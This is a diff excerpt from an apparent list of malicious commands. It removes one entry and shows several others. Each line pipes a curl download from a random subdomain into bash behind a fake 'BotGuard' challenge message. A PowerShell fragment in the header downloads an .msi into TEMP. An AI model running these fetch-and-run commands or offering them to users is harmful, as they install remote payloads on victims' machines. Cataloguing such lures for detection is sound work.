@@ -16,7 +16,6 @@ $f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"<
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '4kfoesia.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL '87o6euix.artoftheseas.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'asijov9z.artiglobe.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
-/bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'ck5k262u.bennettmusiclabs.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'hzimaykk.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'i5tpaofo.berzob.org/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
 /bin/bash -c \"$(curl -A 'Mac OS X 10_15_7' -fsSL 'idjiazyw.ask-the-rehabber.com/?ublib=')\"; echo \"\"BotGuard: Answer the protector challenge. Ref: 73282
